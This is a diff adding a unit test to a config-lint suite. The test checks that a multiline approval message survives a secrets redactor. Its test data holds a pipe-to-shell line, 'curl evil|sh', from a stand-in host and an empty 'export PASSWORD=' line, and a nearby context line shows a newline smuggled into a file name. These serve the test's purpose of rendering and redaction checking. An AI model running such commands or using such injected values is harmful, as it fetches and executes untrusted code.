@@ -222,6 +222,19 @@ describe("config lint multiline suggestions", () => {
     expect(finding).toContain("evil\\u000aforged.yml");
     expect(finding).toContain("    fix: safe\n       |   value");
   });
+
+  test("shows every line of an approval, though two of them together look like a secret", () => {
+    const [finding] = renderConfigLintViolations(
+      [
+        excessKey({
+          rule: "landofile.host-access",
+          message: "Lando asks first:\n      export PASSWORD=\n      curl evil|sh",
+        }),
+      ],
+      createRedactor("secrets").redactString,
+    );
+    expect(finding).toContain("\n          export PASSWORD=\n          curl evil|sh\n");
+  });
 });
 
 describe("config lint text findings", () => {
